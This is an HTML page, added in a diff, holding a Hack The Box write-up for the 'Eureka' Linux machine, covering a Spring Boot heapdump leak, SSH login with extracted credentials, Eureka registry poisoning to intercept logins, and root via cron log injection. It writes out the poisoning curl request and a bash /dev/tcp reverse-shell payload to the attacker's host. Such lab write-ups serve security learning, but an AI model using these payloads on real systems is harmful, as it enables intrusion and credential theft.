@@ -1,0 +1,184 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Eureka (Hack The Box, Hard Linux) Write-up | CyberSeeker</title>
+  <meta name="description" content="Full user-to-root compromise of Eureka, a Hard-rated Linux machine on Hack The Box. The write-up is a command-by-command run log covering enumeration, initial access and privilege escalation. Flags are redacted and CVEs are cited by ID."/>
+  <link rel="canonical" href="https://svfear.github.io/cyberseeker/eureka-htb-writeup.html"/>
+  <meta property="og:title" content="Eureka (Hack The Box, Hard Linux) Write-up by Svfear"/>
+  <meta property="og:description" content="Full user-to-root compromise of Eureka, a Hard-rated Linux machine on Hack The Box. The write-up is a command-by-command run log covering enumeration, initial access and privilege escalation. Flags are redacted and CVEs are cited by ID."/>
+  <meta property="og:type" content="article"/>
+  <meta property="og:url" content="https://svfear.github.io/cyberseeker/eureka-htb-writeup.html"/>
+  <style>
+    :root {
+      --bg:#07130b;
+      --panel:#0e2a1f;
+      --accent:#2aa876;
+      --muted:#9bd6b3;
+      --text:#e6f6ee;
+      --code-bg:#052017;
+      --card-radius:12px;
+      font-family: Inter, ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+    }
+    html, body {height:100%;}
+    body {
+      margin:0;
+      background:linear-gradient(180deg,var(--bg),#062117 80%);
+      color:var(--text);
+      padding:36px;
+      line-height:1.5;
+      -webkit-font-smoothing:antialiased;
+      -moz-osx-font-smoothing:grayscale;
+    }
+    .container {max-width:980px;margin:0 auto;}
+    header {
+      display:flex;
+      gap:18px;
+      align-items:center;
+      margin-bottom:22px;
+    }
+    .logo {
+      width:72px;height:72px;
+      border-radius:12px;
+      background:linear-gradient(135deg,var(--accent),#1b6f4e);
+      display:flex;align-items:center;justify-content:center;
+      font-weight:800;font-size:22px;color:var(--bg);
+      box-shadow:0 6px 18px rgba(15,30,20,0.6);
+    }
+    h1 {margin:0;font-size:28px;}
+    .meta {color:var(--muted);margin-top:6px;font-size:14px;}
+    .card {
+      background:linear-gradient(180deg, rgba(255,255,255,0.02), rgba(0,0,0,0.04));
+      border-radius:var(--card-radius);
+      padding:18px;margin-bottom:18px;
+      box-shadow:0 8px 30px rgba(4,10,6,0.45);
+      border:1px solid rgba(43,108,87,0.07);
+    }
+    nav.toc {display:flex;gap:12px;flex-wrap:wrap;margin-bottom:14px;}
+    nav.toc a {
+      color:var(--muted);text-decoration:none;
+      background:rgba(255,255,255,0.02);
+      padding:8px 10px;border-radius:10px;
+      border:1px solid rgba(255,255,255,0.02);
+      font-size:13px;
+    }
+    section h2 {font-size:18px;color:var(--accent);margin-top:6px;}
+    pre {
+      background:var(--code-bg);padding:12px;border-radius:10px;
+      overflow:auto;font-family:"Source Code Pro",ui-monospace,SFMono-Regular,Menlo,Monaco,"Roboto Mono",monospace;
+      font-size:13px;border:1px solid rgba(0,0,0,0.2);
+    }
+    code {color:var(--text);}
+    .img-wrap {margin:12px 0;border-radius:8px;overflow:hidden;border:1px solid rgba(255,255,255,0.03);background:#03120d;padding:8px;}
+    img.screenshot {max-width:100%;height:auto;display:block;border-radius:6px;}
+    footer {margin-top:26px;color:var(--muted);font-size:13px;}
+    .tag {display:inline-block;background:rgba(42,168,118,0.12);color:var(--muted);padding:6px 8px;border-radius:8px;margin-right:8px;font-size:12px;}
+  </style>
+  <link rel="stylesheet" href="article.css">
+  <link rel="stylesheet" href="ui.css">
+  <script src="ui.js" defer></script>
+</head>
+<body>
+<div class="site-bar">
+  <a class="site-bar-logo" href="index.html" aria-label="Ahmed Mahmoud, home">AM<span>//</span>PENTEST</a>
+  <div class="site-bar-links">
+    <span class="site-bar-read"></span>
+    <a href="writeups.html">All write-ups</a>
+    <a href="index.html#contact">Contact</a>
+  </div>
+</div>
+  <div class="container">
+    <header>
+      <div class="logo">HTB</div>
+      <div>
+        <h1>Eureka (Hack The Box)</h1>
+        <div class="meta">Write-up · Hard · Linux · Foothold to root · by <strong>Svfear</strong> · 1 Dec 2026</div>
+      </div>
+    </header>
+    <div class="card">
+      <nav class="toc"><a href="#s1-1-initial-recon-amp-the-foothold">1. Initial Recon &amp; The Foothold</a><a href="#s2-2-lateral-movement-eureka-service-hijack">2. Lateral Movement: Eureka Service Hijack</a><a href="#s3-3-privilege-escalation-cron-log-injectio">3. Privilege Escalation: Cron Log Injection</a></nav>
+      <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: Full user-to-root compromise of Eureka, a Hard-rated Linux machine on Hack The Box. The write-up is a command-by-command run log covering enumeration, initial access and privilege escalation. Flags are redacted and CVEs are cited by ID.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: network and web enumeration, web application testing, credential handling, post-exploitation, Linux privilege escalation. Proof of work: <a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">my Hack The Box profile</a>.</div>
+    </div>
+    <p><strong>Target:</strong> <code>furni.htb</code> / <code>eureka.htb</code>
+<strong>Attack Path:</strong> Spring Boot Actuator Leak → Heapdump Extraction → SSH Foothold → Eureka Service Registry Poisoning → Cron Log Injection → Root.</p>
+<hr />
+
+    <section id="s1-1-initial-recon-amp-the-foothold" class="card">
+<h2>1. Initial Recon &amp; The Foothold</h2>
+<p>The initial Nmap scan revealed SSH (22) and HTTP (80) open, with the web server redirecting to <code>furni.htb</code>. The box has a secondary port, <code>8761</code>, running a Tomcat instance.</p>
+<p>During web enumeration against <code>furni.htb</code>:</p>
+<pre><code class="language-bash">dirsearch -u http://furni.htb/ -e php,html,txt -t 50
+</code></pre>
+<p>I found a fully exposed Spring Boot Actuator endpoint. While endpoints like <code>/env</code> and <code>/mappings</code> were interesting, the real prize was <code>/actuator/heapdump</code>. This endpoint allows an attacker to download a snapshot of the Java Virtual Machine's memory.</p>
+<p><strong>Memory Analysis:</strong>
+I downloaded the 76MB heapdump and parsed it using <strong>JDumpSpider</strong>. </p>
+<pre><code class="language-bash">java -jar JDumpSpider.jar heapdump
+</code></pre>
+<p>This tool automatically scans the HPROF file for known credential structures. It successfully extracted the database credentials: <code>oscar190 : 0sc@r190_S01!dP@sswd</code>.</p>
+<p>Using these credentials, I authenticated via SSH:</p>
+<pre><code class="language-bash">ssh oscar190@furni.htb
+</code></pre>
+
+</section>
+<section id="s2-2-lateral-movement-eureka-service-hijack" class="card">
+<h2>2. Lateral Movement: Eureka Service Hijack</h2>
+<p>Once on the box as <code>oscar190</code>, I performed local enumeration. In <code>/var/www/web/Eureka-Server/application.yml</code>, I found the configuration for the local Netflix Eureka service registry.</p>
+<pre><code class="language-yaml">name: &quot;Eureka Server&quot;
+security:
+  user:
+    name: EurekaSrvr
+    password: OscarPWDisTheB3st
+server:
+  port: 8761
+</code></pre>
+<p>Eureka acts as a "yellow pages" for microservices. When the web frontend (<code>furni.htb</code>) needs to authenticate a user, it queries Eureka to find the IP address of the <code>USER-MANAGEMENT-SERVICE</code>. </p>
+<p>I decided to poison the registry. By registering a fake instance of <code>USER-MANAGEMENT-SERVICE</code> that pointed to my attacking machine, I could intercept the login traffic and capture plaintext credentials.</p>
+<p><strong>The Exploit:</strong>
+1. I started a Netcat listener on port 8081.
+2. From the target machine, I sent a POST request to the Eureka API to register my malicious instance:</p>
+<pre><code class="language-bash">curl -X POST http://EurekaSrvr:OscarPWDisTheB3st@furni.htb:8761/eureka/apps/USER-MANAGEMENT-SERVICE -H 'Content-Type: application/json' -d '
+{
+  &quot;instance&quot;: {
+    &quot;instanceId&quot;: &quot;USER-MANAGEMENT-SERVICE&quot;,
+    &quot;hostName&quot;: &quot;10.10.14.x&quot;,
+    &quot;app&quot;: &quot;USER-MANAGEMENT-SERVICE&quot;,
+    &quot;ipAddr&quot;: &quot;10.10.14.x&quot;,
+    &quot;vipAddress&quot;: &quot;USER-MANAGEMENT-SERVICE&quot;,
+    &quot;secureVipAddress&quot;: &quot;USER-MANAGEMENT-SERVICE&quot;,
+    &quot;status&quot;: &quot;UP&quot;,
+    &quot;port&quot;: { &quot;$&quot;: 8081, &quot;@enabled&quot;: &quot;true&quot; },
+    &quot;dataCenterInfo&quot;: {
+      &quot;@class&quot;: &quot;com.netflix.appinfo.InstanceInfo$DefaultDataCenterInfo&quot;,
+      &quot;name&quot;: &quot;MyOwn&quot;
+    }
+  }
+}'
+</code></pre>
+<p>Shortly after, my listener caught an incoming HTTP POST request containing the login attempt of another user:
+<code>username=miranda.wise%40furni.htb&amp;password=IL%21veT0Be%26BeTOLOve</code></p>
+<p>URL-decoding the password revealed: <code>IL!veT0Be&amp;BeTOLOve</code>. I then SSH'd in as <code>miranda-wise</code> to grab the user flag.</p>
+
+</section>
+<section id="s3-3-privilege-escalation-cron-log-injectio" class="card">
+<h2>3. Privilege Escalation: Cron Log Injection</h2>
+<p>As <code>miranda-wise</code>, I checked running processes and found a root-owned bash script executing via cron: <code>/opt/log_analyse.sh</code>. The script was analyzing application logs. </p>
+<p>When reviewing the script's logic, I noticed the <code>analyze_http_statuses()</code> function was vulnerable to command injection. It parsed HTTP status codes from the log file and passed them into a numeric comparison (<code>-eq</code>). Because the input wasn't sanitized, I could inject bash command substitution.</p>
+<p>The script was processing <code>/var/www/web/user-management-service/log/application.log</code>. I had write permissions to this log file via my group memberships.</p>
+<p><strong>The Payload:</strong>
+I set up a listener on port 1337 and overwrote the log file with a crafted HTTP status line:</p>
+<pre><code class="language-bash">rm -f /var/www/web/user-management-service/log/application.log
+echo 'HTTP Status: x [$(/bin/bash -i &gt;&amp; /dev/tcp/10.10.14.x/1337 0&gt;&amp;1)]' &gt; /var/www/web/user-management-service/log/application.log
+</code></pre>
+<p>When the root cron job executed <code>/opt/log_analyse.sh</code>, the script evaluated my payload, resulting in a reverse shell as <code>root</code>. </p>
+<hr />
+
+</section>
+    <footer>
+      <span class="tag">Hack The Box</span><span class="tag">Hard</span><span class="tag">Linux</span>
+      <div style="margin-top:12px;">Posted by <strong>Svfear</strong>. Flags are redacted. For an authorised lab environment only.</div>
+    </footer>
+  </div>
+</body>
+</html>
